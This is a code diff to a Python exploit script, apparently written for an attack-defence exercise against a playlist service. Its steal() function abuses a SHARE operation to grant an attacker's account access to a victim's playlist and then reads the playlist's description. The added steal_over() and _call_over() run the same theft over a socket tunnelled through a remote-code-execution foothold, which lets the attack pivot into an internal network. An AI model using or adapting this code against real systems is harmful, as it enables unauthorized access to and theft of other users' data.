@@ -40,6 +40,13 @@ def _call(ip, port, secret, op, payload):
     return body
 
 
+def _call_over(sock, secret, op, payload):
+    sock.sendall(radio.rpc_frame(secret, SID_PLAYLIST, op, payload, rid=1))
+    hdr = _recvn(sock, 56)
+    plen = struct.unpack("<I", hdr[12:16])[0]
+    return _recvn(sock, plen) if plen else b""
+
+
 def steal(playlist_host, playlist_port, secret, attacker_uid, attacker_token, victim_playlist):
     tok = (attacker_token.encode() if isinstance(attacker_token, str) else attacker_token)
     tok = tok.ljust(36, b"\x00")[:36]
@@ -50,6 +57,20 @@ def steal(playlist_host, playlist_port, secret, attacker_uid, attacker_token, vi
                struct.pack("<QQ36s", attacker_uid, victim_playlist, tok))
     assert vp[0] == 0, "VIEW failed"
     # ViewPlaylistResp: status(1) owner(8) title(64) description(512)
+    return vp[1 + 8 + 64:1 + 8 + 64 + 512].split(b"\x00")[0]
+
+
+def steal_over(sock, secret, attacker_uid, attacker_token, victim_playlist):
+    """Same as steal() but over an already-connected socket (e.g. the Front
+    RCE tunnel), so no direct reachability of the internal network is needed."""
+    tok = (attacker_token.encode() if isinstance(attacker_token, str) else attacker_token)
+    tok = tok.ljust(36, b"\x00")[:36]
+    sh = _call_over(sock, secret, OP_SHARE,
+                    struct.pack("<QQ36s", victim_playlist, attacker_uid, tok))
+    assert sh[0] == 0, "SHARE failed"
+    vp = _call_over(sock, secret, OP_VIEW,
+                    struct.pack("<QQ36s", attacker_uid, victim_playlist, tok))
+    assert vp[0] == 0, "VIEW failed"
     return vp[1 + 8 + 64:1 + 8 + 64 + 512].split(b"\x00")[0]
 
 
